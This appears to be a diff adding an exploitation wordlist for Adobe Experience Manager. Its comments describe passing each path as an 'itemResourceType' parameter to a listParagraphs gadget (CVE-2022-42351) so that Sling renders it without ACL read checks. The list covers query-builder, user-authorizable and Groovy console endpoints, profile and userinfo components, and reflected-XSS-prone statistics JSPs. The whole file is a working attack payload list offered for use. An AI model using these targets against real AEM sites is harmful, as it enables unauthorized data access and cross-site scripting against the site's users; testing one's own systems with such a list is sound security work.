@@ -1,0 +1,40 @@
+# itemResourceType targets for the listParagraphs gadget (CVE-2022-42351).
+# Sling invokes these internally without ACL read checks. Format: pass as
+#   ?itemResourceType=<value>&limit=1
+# Mix of servlets (/bin) and /libs JSP/HTL components. Many reflect a param
+# or leak data; treat as a starting catalogue, not exhaustive.
+
+# --- Servlets / endpoints ---
+/bin/querybuilder.json
+/bin/querybuilder.feed
+/bin/wcm/contentfinder/connector/suggestions.json
+/bin/wcm/contentfinder/asset/view.html
+/bin/security/authorizables.json
+/bin/groovyconsole/post.json
+
+# --- Version / about ---
+/libs/granite/ui/components/shell/help/about/about.jsp
+
+# --- Reflected-XSS-prone statistics JSPs (CVE-2022-42348 family) ---
+/libs/cq/statistics/components/queries-by-result/html.jsp
+/libs/cq/statistics/components/queries-by-time/html.jsp
+/libs/cq/statistics/components/searchterms/html.jsp
+
+# --- Granite UI shell / admin components ---
+/libs/granite/ui/components/shell/header/help.jsp
+/libs/granite/ui/components/coral/foundation/page/page.jsp
+/libs/granite/ui/components/coral/foundation/include.jsp
+
+# --- WCM core / page info ---
+/libs/wcm/core/content/sites/jcr:content.json
+/libs/cq/security/components/userinfo/userinfo.jsp
+/libs/cq/security/components/profile/profile.jsp
+
+# --- DAM / asset components ---
+/libs/dam/components/scene7/dynamicmedia/dynamicmedia.html
+/libs/dam/gui/content/assets/jcr:content.json
+
+# --- Foundation legacy components ---
+/libs/foundation/components/text/text.jsp
+/libs/foundation/components/title/title.jsp
+/libs/foundation/components/search/search.jsp
